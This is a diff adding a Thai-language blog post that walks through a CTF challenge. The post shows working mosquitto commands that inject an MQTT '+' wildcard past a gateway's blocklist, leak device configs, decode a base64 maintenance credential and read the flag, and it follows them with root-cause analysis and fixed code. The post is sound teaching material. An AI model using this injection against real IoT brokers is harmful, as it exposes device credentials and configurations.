@@ -1,0 +1,472 @@
+<!DOCTYPE html>
+
+<html lang="th">
+<head>
+<script>
+(function(){var s=localStorage.getItem('siteLang');var a=(navigator.language||'').toLowerCase().startsWith('th')?'th':'en';document.documentElement.classList.add('lang-'+(s||a));})();
+</script>
+<meta charset="utf-8"/>
+<meta content="width=device-width, initial-scale=1.0" name="viewport"/>
+<title>Wildcard Gateway: เฉลยโจทย์ WTCTT2026 หมวด IoT (Hard) | Sabastiaz</title>
+<meta content="Gateway กัน wildcard # แต่ลืม + ทำให้บัญชี guest ดึง config ของทุกอุปกรณ์ได้" name="description"/>
+<meta content="Ratthapong Sommanus (Sabastiaz)" name="author"/>
+<meta content="index, follow" name="robots"/>
+<meta content="#1a1008" name="theme-color"/>
+<meta content="Wildcard Gateway: เฉลยโจทย์ WTCTT2026 หมวด IoT (Hard) | Sabastiaz" property="og:title"/>
+<meta content="Gateway กัน wildcard # แต่ลืม + ทำให้บัญชี guest ดึง config ของทุกอุปกรณ์ได้" property="og:description"/>
+<meta content="https://sabastiaz.lol/pic/thumb/wtctt-wildcard-gateway.jpg" property="og:image"/>
+<meta content="summary_large_image" name="twitter:card"/>
+<link href="../style.css" rel="stylesheet"/>
+<link href="../nav.css?v=1797574476" rel="stylesheet"/>
+<link href="../favicon.ico?v=6" rel="icon" type="image/x-icon"/>
+<link href="../favicon-32.png?v=6" rel="icon" sizes="32x32" type="image/png"/>
+<link href="../favicon-16.png?v=6" rel="icon" sizes="16x16" type="image/png"/>
+<link href="https://sabastiaz.lol/blog/wildcard-gateway-wtctt-2026.html" rel="canonical"/>
+
+<style>
+    .post-cover{margin:0 0 1.6rem;border-radius:8px;overflow:hidden;border:1px solid rgba(201,168,76,.18);aspect-ratio:16/9;background:rgba(0,0,0,.3)}
+    .post-cover img{display:block;width:100%;height:100%;object-fit:cover}
+    .post-cover{margin:0 0 1.6rem;border-radius:8px;overflow:hidden;border:1px solid rgba(201,168,76,.18);background:rgba(0,0,0,.3)}
+    .post-cover img{display:block;width:100%;height:auto}
+    .post-back{display:inline-flex;align-items:center;gap:.4rem;font-family:'Cinzel',serif;font-size:.7rem;letter-spacing:.12em;color:var(--text-muted);text-decoration:none;margin-bottom:2rem;transition:color .2s}
+    .post-back:hover{color:var(--gold)}
+    .post-header{margin-bottom:3rem;padding-bottom:2rem;border-bottom:1px solid rgba(201,168,76,.15)}
+    .post-tags{display:flex;gap:.5rem;flex-wrap:wrap;margin-bottom:1rem}
+    .post-tag{font-family:'Cinzel',serif;font-size:.6rem;letter-spacing:.08em;padding:.15rem .5rem;border-radius:2px}
+    .tag-en    {color:#6bc5d2;background:rgba(107,197,210,.1);border:1px solid rgba(107,197,210,.22)}
+    .tag-th    {color:#c39bd3;background:rgba(195,155,211,.1);border:1px solid rgba(195,155,211,.22)}
+    .tag-cert  {color:var(--gold2);background:rgba(201,168,76,.1);border:1px solid rgba(201,168,76,.22)}
+    .tag-lab   {color:#5dba6a;background:rgba(93,186,106,.1);border:1px solid rgba(93,186,106,.22)}
+    .tag-pentest{color:#e07b5a;background:rgba(224,123,90,.1);border:1px solid rgba(224,123,90,.22)}
+    .tag-life  {color:#a89bc2;background:rgba(168,155,194,.1);border:1px solid rgba(168,155,194,.22)}
+    .tag-ctf   {color:#63d4af;background:rgba(99,212,175,.1);border:1px solid rgba(99,212,175,.22)}
+    .post-meta-row{display:flex;align-items:center;gap:1.2rem;margin-bottom:1.2rem;font-size:.78rem;color:var(--text-muted)}
+    .post-meta-row .dot{opacity:.3}
+    .post-title{font-family:'Cinzel',serif;font-size:clamp(1.3rem,4vw,2rem);font-weight:700;color:var(--text);line-height:1.35;margin:0}
+    .post-body{max-width:740px;line-height:1.9;color:var(--text-muted);font-size:.97rem}
+    .post-body h2{font-family:'Cinzel',serif;font-size:1.05rem;font-weight:600;color:var(--gold);margin:2.5rem 0 1rem;padding-bottom:.4rem;border-bottom:1px solid rgba(201,168,76,.15)}
+    .post-body h3{font-family:'Cinzel',serif;font-size:.88rem;font-weight:600;color:var(--text);margin:1.8rem 0 .8rem}
+    .post-body h4{font-family:'Cinzel',serif;font-size:.8rem;font-weight:600;color:var(--text-muted);margin:1.4rem 0 .6rem}
+    .post-body p{margin:0 0 1.2rem}
+    .post-body ul,.post-body ol{padding-left:1.5rem;margin:0 0 1.2rem}
+    .post-body li{margin-bottom:.4rem}
+    .post-body strong{color:var(--text)}
+    .post-body em{font-style:italic}
+    .post-body code{font-family:'Courier New',monospace;font-size:.84rem;background:rgba(201,168,76,.07);border:1px solid rgba(201,168,76,.15);padding:.1rem .35rem;border-radius:3px;color:var(--gold2)}
+    .post-body pre{background:rgba(0,0,0,.45);border:1px solid rgba(201,168,76,.15);border-radius:4px;padding:1.2rem 1.4rem;overflow-x:auto;margin:0 0 1.5rem}
+    .post-body pre code{background:none;border:none;padding:0;font-size:.82rem;line-height:1.45;color:#c9c9c9}
+    .post-body table{width:100%;border-collapse:collapse;margin:0 0 1.5rem;font-size:.86rem}
+    .post-body th{font-family:'Cinzel',serif;font-size:.65rem;letter-spacing:.06em;color:var(--gold);text-align:left;padding:.6rem .8rem;border-bottom:1px solid rgba(201,168,76,.25)}
+    .post-body td{padding:.5rem .8rem;border-bottom:1px solid rgba(201,168,76,.08)}
+    .post-body tr:nth-child(even) td{background:rgba(201,168,76,.02)}
+    .post-body blockquote{border-left:3px solid var(--gold);padding:.8rem 1.4rem;margin:0 0 1.5rem;background:rgba(201,168,76,.04);border-radius:0 4px 4px 0;font-style:italic}
+    .post-body a{color:var(--gold);text-decoration:none}
+    .post-body a:hover{text-decoration:underline}
+    .post-body figure{margin:1.5rem 0 2rem;text-align:center}
+    .post-body figure img{max-width:100%;border-radius:6px;border:1px solid rgba(201,168,76,.12)}
+    .post-body figcaption{font-size:.75rem;color:var(--text-muted);margin-top:.5rem;font-style:italic}
+    .post-body hr{border:none;border-top:1px solid rgba(201,168,76,.15);margin:2rem 0}
+    .source-box{background:rgba(201,168,76,.05);border:1px solid rgba(201,168,76,.2);border-radius:4px;padding:.9rem 1.2rem;margin:0 0 2rem;font-size:.82rem}
+    .source-box p{margin:0 0 .25rem}
+    .source-box p:last-child{margin:0}
+    .post-footer{margin-top:4rem;padding-top:2.5rem;border-top:1px solid rgba(201,168,76,.15);display:flex;align-items:center;justify-content:space-between;flex-wrap:wrap;gap:1.5rem}
+    .author-card{display:flex;align-items:center;gap:1rem}
+    .author-avatar{width:48px;height:48px;border-radius:50%;object-fit:cover;border:2px solid rgba(201,168,76,.3)}
+    .author-name{font-family:'Cinzel',serif;font-size:.85rem;font-weight:600;color:var(--text)}
+    .author-creds{font-size:.7rem;color:var(--text-muted);margin-top:.2rem}
+  .share-section{margin-top:3rem;padding:1.5rem 0;border-top:1px solid rgba(201,168,76,.1)}
+.share-label{font-family:'Cinzel',serif;font-size:.75rem;color:var(--text-muted);letter-spacing:.12em;text-transform:uppercase;display:block;margin-bottom:.9rem}
+.share-buttons{display:flex;gap:.6rem;flex-wrap:wrap}
+.share-btn{display:inline-flex;align-items:center;gap:.45rem;padding:.45rem .9rem;border-radius:4px;font-size:.75rem;font-family:'Cinzel',serif;text-decoration:none;cursor:pointer;border:1px solid rgba(201,168,76,.25);background:rgba(201,168,76,.04);color:var(--text-muted);transition:border-color .2s,color .2s,background .2s}
+.share-btn:hover{border-color:var(--gold);color:var(--gold);background:rgba(201,168,76,.08)}
+.share-btn svg{flex-shrink:0}
+.lb[lang="en"]{display:none}
+html.lang-en .lb[lang="th"]{display:none}
+html.lang-en .lb[lang="en"]{display:block}
+.lang-pill{display:inline-flex;border:1px solid rgba(201,168,76,.3);border-radius:20px;overflow:hidden;font-family:'Cinzel',serif;font-size:.65rem;letter-spacing:.08em}
+.lang-pill a{padding:.28rem .6rem;text-decoration:none;color:var(--text-muted);transition:color .15s,background .15s;line-height:1}
+.lang-pill a.active{background:rgba(201,168,76,.18);color:var(--gold);pointer-events:none}
+.lang-pill a:not(.active):hover{background:rgba(201,168,76,.08);color:var(--text)}
+
+  .post-navlinks{display:flex;justify-content:space-between;gap:1rem;margin-top:1.5rem;flex-wrap:wrap}
+  .post-navlink{flex:1;min-width:200px;background:var(--surface2);border:1px solid rgba(201,168,76,.13);border-radius:4px;padding:1rem 1.2rem;text-decoration:none;transition:all .25s;display:flex;flex-direction:column;gap:.3rem}
+  .post-navlink:hover{border-color:rgba(201,168,76,.4);transform:translateY(-2px)}
+  .post-navlink.next{text-align:right;align-items:flex-end}
+  .post-navlink-label{font-family:'Cinzel',serif;font-size:.6rem;letter-spacing:.12em;text-transform:uppercase;color:var(--text-muted)}
+  .post-navlink-title{font-size:.85rem;color:var(--gold2);line-height:1.4}
+
+  .toc-toggle{position:fixed;top:6rem;left:1.25rem;z-index:850;width:2.4rem;height:2.4rem;border-radius:50%;background:rgba(12,10,8,.85);border:1px solid rgba(201,168,76,.3);color:var(--gold);font-size:1rem;cursor:pointer;display:flex;align-items:center;justify-content:center;backdrop-filter:blur(4px);transition:border-color .2s}
+  .toc-toggle:hover{border-color:var(--gold)}
+  .toc-panel{position:fixed;top:9.5rem;left:1.25rem;z-index:849;width:240px;max-height:60vh;overflow-y:auto;background:rgba(12,10,8,.95);border:1px solid rgba(201,168,76,.25);border-radius:6px;padding:1rem;display:none;backdrop-filter:blur(6px)}
+  .toc-panel.open{display:block}
+  .toc-panel-label{font-family:'Cinzel',serif;font-size:.6rem;letter-spacing:.14em;text-transform:uppercase;color:var(--gold);opacity:.7;margin-bottom:.6rem}
+  .toc-list{list-style:none;margin:0;padding:0;display:flex;flex-direction:column;gap:.4rem}
+  .toc-list a{font-size:.78rem;color:var(--text-muted);text-decoration:none;line-height:1.4;display:block}
+  .toc-list a:hover{color:var(--gold)}
+  @media (max-width:1100px){.toc-toggle,.toc-panel{display:none}}
+  /* Page backdrop: this post's cover art, dimmed so the text stays readable */
+  body::before{content:'';position:fixed;inset:0;z-index:-1;pointer-events:none;
+    background:radial-gradient(ellipse 90% 70% at 50% 0%,rgba(10,9,14,.55),rgba(10,9,14,.92) 70%),
+               linear-gradient(180deg,rgba(10,9,14,.35) 0%,rgba(10,9,14,.9) 55%,#0a090e 100%),
+               url('../pic/thumb/hogweird.jpg') center top/cover no-repeat;
+    filter:saturate(.9)}
+  /* Readability over the backdrop: larger, brighter text on a soft reading panel */
+  .page .content{max-width:880px;margin:0 auto;padding:2.4rem clamp(1.2rem,4vw,3.2rem) 3rem;
+    background:linear-gradient(180deg,rgba(12,10,16,.78),rgba(12,10,16,.9));border:1px solid rgba(201,168,76,.14);border-radius:14px;
+    box-shadow:0 30px 80px rgba(0,0,0,.55);backdrop-filter:blur(6px);-webkit-backdrop-filter:blur(6px)}
+  .post-body{position:relative;max-width:none;font-size:1.12rem;line-height:1.85;color:#ddd3bd}
+  .post-body strong,.post-body b{color:#f3e7c8}
+  .post-body h2{font-size:1.3rem}
+  .post-body h3{font-size:1.08rem}
+  .post-body code{font-size:.95rem}
+  .post-body pre code{font-size:.92rem}
+  .post-body img{display:block;max-width:100%;height:auto;margin:1.4rem auto;border-radius:8px}
+  .post-title{font-size:clamp(1.5rem,3.6vw,2.4rem)}
+  .post-meta-row{font-size:.88rem}
+  @media (max-width:640px){.page .content{border-radius:0;border-left:0;border-right:0}.post-body{font-size:1.04rem}}
+  .post-body table{display:block;max-width:100%;overflow-x:auto}
+  .post-body a,.post-body code{overflow-wrap:anywhere}
+</style>
+</head>
+<body>
+<canvas id="stars-canvas"></canvas>
+<nav>
+<a class="nav-logo" href="../index.html">Sabastiaz 🪄</a>
+<ul class="nav-links"><li><a href="../index.html">Home</a></li><li><a href="../about.html">About</a></li><li class="nav-group"><span class="nav-group-btn" tabindex="0">Mastery ▾</span><ul class="nav-drop"><li><a href="../skills.html"><b>Spells</b><small>Certifications</small></a></li><li><a href="../tools.html"><b>Arsenal</b><small>Tools &amp; projects</small></a></li><li><a href="../honor.html"><b>Honours</b><small>Awards &amp; recognition</small></a></li></ul></li><li class="nav-group is-active"><span class="nav-group-btn" tabindex="0">Archives ▾</span><ul class="nav-drop"><li><a href="../writings.html"><b>Tomes</b><small>Blog &amp; research</small></a></li><li><a class="active" href="../trials.html"><b>Trials</b><small>Labs &amp; challenges</small></a></li></ul></li><li><a href="../wowza.html">Wowza</a></li><li><a href="../event.html">Events</a></li><li><a href="../changelog.html">Updates</a></li><li><a href="../contact.html">Owl Post</a></li><li><a href="../book-of-light.html">📖</a></li><li><a href="../cocacola.html">🥤</a></li></ul>
+
+<div class="lang-pill" id="lang-pill">
+<a class="lang-th" href="#">TH</a>
+<a class="lang-en" href="#">EN</a>
+</div>
+<button aria-expanded="false" aria-label="Menu" class="nav-hamburger" id="nav-hamburger"><span></span><span></span><span></span></button>
+</nav>
+
+<button class="toc-toggle" id="toc-toggle" aria-label="Table of contents">📜</button>
+<div class="toc-panel" id="toc-panel">
+  <div class="toc-panel-label">✦ Table of Contents ✦</div>
+  <ul class="toc-list" id="toc-list"></ul>
+</div>
+
+<div class="page">
+<div class="content">
+<a class="post-back" href="../trials.html">← Back to Trials</a>
+<div class="post-header">
+<div class="post-cover"><img alt="Wildcard Gateway" src="../pic/thumb/wtctt-wildcard-gateway.jpg"/></div>
+<div class="post-tags">
+<span class="post-tag tag-th">TH</span>
+<span class="post-tag tag-ctf">CTF</span>
+<span class="post-tag tag-lab">IoT</span>
+</div>
+<div class="post-meta-row">
+<span>December 25, 2026</span><span class="dot">✦</span><span>4 min read</span>
+</div>
+<h1 class="post-title">Wildcard Gateway: เฉลยโจทย์ WTCTT2026 หมวด IoT (Hard)</h1>
+</div>
+
+<div class="post-body">
+<p><strong>CTF Write-up</strong> | หมวด IoT | ระดับ Hard | 300 คะแนน</p>
+<blockquote><p>บทความนี้มีเฉลยและ flag ทั้งหมด</p></blockquote>
+<h2>สารบัญ</h2>
+<ol><li>โจทย์</li><li>พื้นฐาน MQTT</li><li>ภาพรวมการโจมตี</li><li>ขั้นตอนอย่างละเอียด</li><li>ทำไมถึงเกิดช่องโหว่</li><li>วิธีแก้</li><li>บทเรียน</li></ol>
+<h2>1. โจทย์</h2>
+<blockquote><p>บริษัท Wowza ติดตั้งเซนเซอร์ IoT ทั่วอาคาร ทุกตัวคุยกันผ่าน MQTT Broker ตัวเดียว</p>
+<p>คุณเก็บเซนเซอร์เก่าได้จากถังขยะ ข้างในยังมีบัญชี <code>guest</code> / <code>guest</code> ฝ่าย IT บอกว่าไม่เป็นไร เพราะบัญชีนี้อ่านอะไรสำคัญไม่ได้</p>
+<p>จงพิสูจน์ว่าเขาคิดผิด</p></blockquote>
+<p>ที่ได้มา: <code>mqtt://&lt;host&gt;:1883</code> และบัญชี <code>guest</code> / <code>guest</code></p>
+<h2>2. พื้นฐาน MQTT</h2>
+<p>MQTT เป็นโปรโตคอลแบบ publish/subscribe ที่อุปกรณ์ IoT ใช้กันมาก อุปกรณ์ไม่ได้คุยกันตรงๆ แต่ส่งข้อความผ่าน <strong>broker</strong> โดยระบุ <strong>topic</strong> ซึ่งหน้าตาคล้าย path</p>
+<pre><code>   เซนเซอร์ ── publish ──▶ ┌────────┐ ── ส่งต่อ ──▶ ผู้ที่ subscribe ไว้
+                           │ Broker │
+   กล้อง    ── publish ──▶ └────────┘ ── ส่งต่อ ──▶ ผู้ที่ subscribe ไว้</code></pre>
+<p>คำที่ต้องรู้</p>
+<table><thead><tr><th>คำ</th><th>ความหมาย</th></tr></thead><tbody><tr><td>topic</td><td>ที่อยู่ของข้อความ เช่น <code>wowza/devices/sensor-07/config</code></td></tr><tr><td><code>+</code></td><td>wildcard แทนหนึ่งระดับพอดี</td></tr><tr><td><code>#</code></td><td>wildcard แทนทุกระดับที่เหลือ ต้องอยู่ท้ายสุด</td></tr><tr><td>retained</td><td>ข้อความที่ broker เก็บไว้ส่งให้คนที่มา subscribe ทีหลัง</td></tr><tr><td>ACL</td><td>กฎว่าบัญชีไหนอ่านหรือเขียน topic ใดได้</td></tr></tbody></table>
+<p>ตัวอย่าง: <code>wowza/devices/+/config</code> ครอบคลุม config ของทุกอุปกรณ์ ส่วน <code>wowza/#</code> ครอบคลุมทุกอย่างใต้ <code>wowza</code></p>
+<h2>3. ภาพรวมการโจมตี</h2>
+<h3>ระบบตอนใช้งานปกติ</h3>
+<pre><code> guest                      Broker                     Gateway (สิทธิ์สูง)
+   │                          │                             │
+   │ ① คำขอ device_id         │                             │
+   │ ───────────────────────▶ │ ──────────────────────────▶ │
+   │                          │                             │ ค้น config
+   │                          │        ② คำตอบ              │
+   │ ◀─────────────────────── │ ◀────────────────────────── │</code></pre>
+<p><code>guest</code> อ่าน config เองไม่ได้ แต่ gateway อ่านได้และตอบแทนให้</p>
+<h3>Flow การโจมตี</h3>
+<pre><code> ┌─────────────────────────────────┐
+ │ 1. subscribe '#' ด้วย guest     │  ได้: วิธีส่งคำขอ diagnostics
+ └───────────────┬─────────────────┘
+                 ▼
+ ┌─────────────────────────────────┐
+ │ 2. ลองคำขอปกติ (sensor-07)      │  ได้: รูปแบบคำตอบ
+ └───────────────┬─────────────────┘
+                 ▼
+ ┌─────────────────────────────────┐
+ │ 3. ฉีด wildcard ใน device_id    │  '#' ถูกกัน แต่ '+' ผ่าน
+ └───────────────┬─────────────────┘
+                 ▼
+ ┌─────────────────────────────────┐
+ │ 4. ถอด base64 ของ provisioning  │  ได้: บัญชี maint
+ └───────────────┬─────────────────┘
+                 ▼
+ ┌─────────────────────────────────┐
+ │ 5. อ่าน wowza/maint/#           │  ได้: FLAG
+ └─────────────────────────────────┘</code></pre>
+<h2>4. ขั้นตอนอย่างละเอียด</h2>
+<h3>ขั้นที่ 0: เตรียมเครื่องมือ</h3>
+<p>ใช้ <code>mosquitto_sub</code> (รับข้อความ) และ <code>mosquitto_pub</code> (ส่งข้อความ)</p>
+<pre><code># macOS
+brew install mosquitto
+
+# Debian / Ubuntu
+sudo apt install mosquitto-clients</code></pre>
+<p>กำหนดที่อยู่ของโจทย์ในทุกหน้าต่าง terminal ที่จะใช้ (แทน <code>127.0.0.1</code> ด้วย IP จริง)</p>
+<pre><code>export HOST=127.0.0.1</code></pre>
+<p>ความหมายของ option ที่ใช้ในบทความ</p>
+<table><thead><tr><th>option</th><th>ความหมาย</th></tr></thead><tbody><tr><td><code>-h</code></td><td>ที่อยู่ broker</td></tr><tr><td><code>-u</code> / <code>-P</code></td><td>username / password</td></tr><tr><td><code>-t</code></td><td>topic</td></tr><tr><td><code>-v</code></td><td>แสดงชื่อ topic หน้าข้อความ</td></tr><tr><td><code>-i</code></td><td>กำหนด client ID</td></tr><tr><td><code>-m</code></td><td>ข้อความที่จะส่ง</td></tr></tbody></table>
+<h3>ขั้นที่ 1: สำรวจว่ามองเห็นอะไร</h3>
+<p><strong>เป้าหมาย:</strong> หาว่าบัญชี <code>guest</code> อ่านอะไรได้บ้าง</p>
+<pre><code>mosquitto_sub -h $HOST -u guest -P guest -t '#' -v</code></pre>
+<p>ต้องครอบ <code>'#'</code> ด้วย quote ไม่งั้น shell อาจตีความเป็น comment</p>
+<p><strong>ผลลัพธ์</strong></p>
+<pre><code>wowza/public/info {"service": "Wowza IoT Gateway", "diagnostics": {"request_topic": "wowza/public/diag/request", "payload": {"device_id": "sensor-07", "reply_to": "wowza/public/reply/&lt;your client id&gt;"}}}</code></pre>
+<p>กด <code>Ctrl+C</code> เพื่อออก</p>
+<p><strong>วิเคราะห์:</strong> เราใช้ <code>#</code> แต่เห็นแค่ข้อความเดียว แปลว่า ACL ทำงานอยู่ แต่ประกาศนี้บอกข้อมูลสำคัญ</p>
+<ul><li>มี <strong>gateway</strong> รอรับคำขอที่ <code>wowza/public/diag/request</code></li><li>เราส่ง <code>device_id</code> เข้าไปได้ ซึ่งเป็น input ที่เราควบคุม</li><li>คำตอบจะมาที่ <code>reply_to</code></li></ul>
+<h3>ขั้นที่ 2: ลองใช้งานตามปกติ</h3>
+<p><strong>เป้าหมาย:</strong> ดูรูปแบบคำตอบก่อนโจมตี</p>
+<p>ใช้ terminal สองหน้าต่าง</p>
+<p><strong>หน้าต่าง A</strong> เปิดรอคำตอบ (ปล่อยค้างไว้จนจบขั้นที่ 3)</p>
+<pre><code>mosquitto_sub -h $HOST -u guest -P guest -i me123 -t wowza/public/reply/me123 -v</code></pre>
+<p>broker อนุญาตให้อ่านเฉพาะ reply topic ที่ลงท้ายด้วย client ID ของเรา ค่าหลัง <code>-i</code> กับท้าย topic จึงต้องตรงกัน ควรใช้ค่าที่ไม่ซ้ำคนอื่นแทน <code>me123</code> เพราะถ้า client ID ชนกัน broker จะตัดการเชื่อมต่อเดิม</p>
+<p><strong>หน้าต่าง B</strong> ส่งคำขอ</p>
+<pre><code>mosquitto_pub -h $HOST -u guest -P guest -t wowza/public/diag/request \
+  -m '{"device_id":"sensor-07","reply_to":"wowza/public/reply/me123"}'</code></pre>
+<p><strong>ผลลัพธ์ในหน้าต่าง A</strong></p>
+<pre><code>wowza/public/reply/me123 {"results": [{"device_id": "sensor-07", "type": "temperature", "interval": 30}]}</code></pre>
+<p><strong>วิเคราะห์:</strong> คำตอบเป็น list ชื่อ <code>results</code> ทั้งที่ขออุปกรณ์เดียว น่าสงสัยว่าข้างหลังค้นหาด้วย pattern ไม่ได้หยิบตามชื่อตรงๆ สมมติฐานคือ gateway สร้าง topic filter แบบนี้</p>
+<pre><code>wowza/devices/{device_id}/config</code></pre>
+<h3>ขั้นที่ 3: ฉีด wildcard</h3>
+<p><strong>เป้าหมาย:</strong> ให้ pattern ครอบคลุมอุปกรณ์อื่น</p>
+<p><strong>3.1</strong> ลอง <code>#</code> ก่อน (หน้าต่าง B)</p>
+<pre><code>mosquitto_pub -h $HOST -u guest -P guest -t wowza/public/diag/request \
+  -m '{"device_id":"#","reply_to":"wowza/public/reply/me123"}'</code></pre>
+<pre><code>{"error": "invalid device_id"}</code></pre>
+<p>ถูกกัน แต่ error นี้ต่างจากตอนใส่ชื่อที่ไม่มีจริง ซึ่งได้ <code>{"error": "unknown device"}</code> แปลว่ามีการกรองตัวอักษรบางตัวโดยเฉพาะ</p>
+<p><strong>3.2</strong> ลอง wildcard อีกตัวคือ <code>+</code></p>
+<pre><code>mosquitto_pub -h $HOST -u guest -P guest -t wowza/public/diag/request \
+  -m '{"device_id":"+","reply_to":"wowza/public/reply/me123"}'</code></pre>
+<p><strong>ผลลัพธ์</strong> (จัดบรรทัดให้อ่านง่าย)</p>
+<pre><code>{
+  "results": [
+    {"device_id": "sensor-07", "type": "temperature", "interval": 30},
+    {"device_id": "camera-02", "type": "ip-camera", "rtsp_password": "***"},
+    {"device_id": "gateway-01", "type": "gateway", "admin_password": "***",
+     "provisioning": "bWFpbnQ6TTRpbnQtN2YzYTlj"}
+  ]
+}</code></pre>
+<p><strong>วิเคราะห์:</strong> ได้ config ของทุกอุปกรณ์ รหัสผ่านถูกปิดเป็น <code>***</code> แต่ <code>gateway-01</code> มี field <code>provisioning</code> ที่ไม่ถูกปิด</p>
+<h3>ขั้นที่ 4: ถอดค่า provisioning</h3>
+<p><strong>เป้าหมาย:</strong> ดูว่าข้อความนั้นคืออะไร</p>
+<p>ค่านี้ใช้ตัวอักษร A-Z a-z 0-9 ล้วน และยาวหาร 4 ลงตัว มีลักษณะของ base64</p>
+<pre><code>echo 'bWFpbnQ6TTRpbnQtN2YzYTlj' | base64 -d</code></pre>
+<pre><code>maint:M4int-7f3a9c</code></pre>
+<p><strong>วิเคราะห์:</strong> รูปแบบ <code>user:password</code> ได้บัญชี maintenance แล้ว base64 เป็นแค่การแปลงรูปแบบ ไม่ใช่การเข้ารหัส ใครก็ถอดได้</p>
+<h3>ขั้นที่ 5: อ่าน flag</h3>
+<p><strong>เป้าหมาย:</strong> ใช้สิทธิ์ที่สูงขึ้นอ่าน topic ของฝ่ายดูแลระบบ</p>
+<pre><code>mosquitto_sub -h $HOST -u maint -P 'M4int-7f3a9c' -t 'wowza/maint/#' -v</code></pre>
+<p><strong>ผลลัพธ์</strong></p>
+<pre><code>wowza/maint/flag WTCTT2026{w1ldc4rd_1s_n0t_4_d3v1c3_1d}</code></pre>
+<p>flag เป็น retained message จึงได้รับทันทีที่ subscribe</p>
+<p><strong>Flag:</strong> <code>WTCTT2026{w1ldc4rd_1s_n0t_4_d3v1c3_1d}</code></p>
+<h3>ถ้าทำแล้วไม่ได้ผล</h3>
+<table><thead><tr><th>อาการ</th><th>สาเหตุที่น่าจะเป็น</th></tr></thead><tbody><tr><td>ไม่มีคำตอบในหน้าต่าง A</td><td>ค่าหลัง <code>-i</code> ไม่ตรงกับท้าย topic หรือยังไม่ได้เปิดรอก่อนส่ง</td></tr><tr><td>ส่งคำขอแล้วเงียบ</td><td>JSON ผิดรูป หรือ <code>reply_to</code> ไม่ได้ขึ้นต้นด้วย <code>wowza/public/reply/</code></td></tr><tr><td><code>Connection Refused: not authorised</code></td><td>username หรือ password ผิด</td></tr></tbody></table>
+<h2>5. ทำไมถึงเกิดช่องโหว่</h2>
+<p>โค้ดส่วนที่มีปัญหาใน gateway</p>
+<pre><code>if "/" in device_id or "#" in device_id:
+    return reply_to, {"error": "invalid device_id"}
+pattern = f"wowza/devices/{device_id}/config"
+found = [{k: "***" if "password" in k else v for k, v in config.items()}
+         for topic, config in CONFIGS.items() if mqtt.topic_matches_sub(pattern, topic)]</code></pre>
+<table><thead><tr><th>ข้อผิดพลาด</th><th>ผลที่ตามมา</th></tr></thead><tbody><tr><td>ใช้ blocklist กัน <code>/</code> กับ <code>#</code> แต่ลืม <code>+</code></td><td>ขอข้อมูลได้ทุกอุปกรณ์</td></tr><tr><td>ไม่ตรวจว่าผู้ขอมีสิทธิ์ดูอุปกรณ์นั้นไหม</td><td><code>guest</code> ได้ข้อมูลผ่านสิทธิ์ของ gateway</td></tr><tr><td>ปิดข้อมูลลับโดยดูจากชื่อ field</td><td><code>provisioning</code> หลุด</td></tr></tbody></table>
+<p>รูปแบบ "บริการสิทธิ์สูงถูกหลอกให้ทำงานแทนผู้โจมตี" เรียกว่า <strong>confused deputy</strong></p>
+<h2>6. วิธีแก้</h2>
+<p>กำหนดรูปแบบที่ยอมรับ (allowlist) ค้นด้วยชื่อตรงๆ และส่งออกเฉพาะ field ที่ตั้งใจให้เห็น</p>
+<pre><code>if not re.fullmatch(r"[a-z0-9-]{1,64}", device_id):
+    return reply_to, {"error": "invalid device_id"}
+config = CONFIGS.get(f"wowza/devices/{device_id}/config")
+if config is None:
+    return reply_to, {"error": "unknown device"}
+public = {k: config[k] for k in ("device_id", "type", "interval") if k in config}
+return reply_to, {"results": [public]}</code></pre>
+<p>นอกจากนี้ควร</p>
+<ul><li>ตรวจว่าผู้ขอมีสิทธิ์ดูอุปกรณ์นั้น</li><li>ไม่เก็บรหัสผ่านไว้ใน config ที่ diagnostics อ่านได้</li><li>ไม่ใช้บัญชีอย่าง <code>guest</code> / <code>guest</code> และล้างข้อมูลในอุปกรณ์ก่อนทิ้ง</li><li>เปิด TLS ให้ broker เพราะการเชื่อมต่อในโจทย์ส่งรหัสผ่านแบบไม่เข้ารหัส</li></ul>
+<h2>7. บทเรียน</h2>
+<p>ACL ของ broker ในข้อนี้ทำงานถูกต้อง <code>guest</code> อ่าน topic ลับเองไม่ได้เลย แต่มีบริการที่สิทธิ์สูงกว่ารับคำสั่งจาก <code>guest</code> และเอา input ไปใช้โดยตรวจไม่ครบ ระบบ IoT จะปลอดภัยได้ต้องตรวจทั้งที่ broker <strong>และ</strong> ที่ทุกบริการซึ่งทำงานแทนคนอื่น</p>
+</div>
+
+<div class="share-section">
+<span class="share-label">แชร์บทความนี้</span>
+<div class="share-buttons">
+<a class="share-btn share-x" href="#" rel="noopener noreferrer" target="_blank">
+<svg fill="currentColor" height="14" viewbox="0 0 24 24" width="14"><path d="M18.244 2.25h3.308l-7.227 8.26 8.502 11.24H16.17l-4.714-6.231-5.401 6.231H2.742l7.733-8.835L1.254 2.25H8.08l4.253 5.622zm-1.161 17.52h1.833L7.084 4.126H5.117z"></path></svg>
+          X / Twitter
+        </a>
+<a class="share-btn share-li" href="#" rel="noopener noreferrer" target="_blank">
+<svg fill="currentColor" height="14" viewbox="0 0 24 24" width="14"><path d="M20.447 20.452h-3.554v-5.569c0-1.328-.027-3.037-1.852-3.037-1.853 0-2.136 1.445-2.136 2.939v5.667H9.351V9h3.414v1.561h.046c.477-.9 1.637-1.85 3.37-1.85 3.601 0 4.267 2.37 4.267 5.455v6.286zM5.337 7.433a2.062 2.062 0 0 1-2.063-2.065 2.064 2.064 0 1 1 2.063 2.065zm1.782 13.019H3.555V9h3.564v11.452zM22.225 0H1.771C.792 0 0 .774 0 1.729v20.542C0 23.227.792 24 1.771 24h20.451C23.2 24 24 23.227 24 22.271V1.729C24 .774 23.2 0 22.222 0h.003z"></path></svg>
+          LinkedIn
+        </a>
+<a class="share-btn share-fb" href="#" rel="noopener noreferrer" target="_blank">
+<svg fill="currentColor" height="14" viewbox="0 0 24 24" width="14"><path d="M24 12.073c0-6.627-5.373-12-12-12s-12 5.373-12 12c0 5.99 4.388 10.954 10.125 11.854v-8.385H7.078v-3.47h3.047V9.43c0-3.007 1.792-4.669 4.533-4.669 1.312 0 2.686.235 2.686.235v2.953H15.83c-1.491 0-1.956.925-1.956 1.874v2.25h3.328l-.532 3.47h-2.796v8.385C19.612 23.027 24 18.062 24 12.073z"></path></svg>
+          Facebook
+        </a>
+<button class="share-btn share-copy" onclick="copyLink(this)">
+<svg fill="none" height="14" stroke="currentColor" stroke-width="2" viewbox="0 0 24 24" width="14"><rect height="13" rx="2" ry="2" width="13" x="9" y="9"></rect><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"></path></svg>
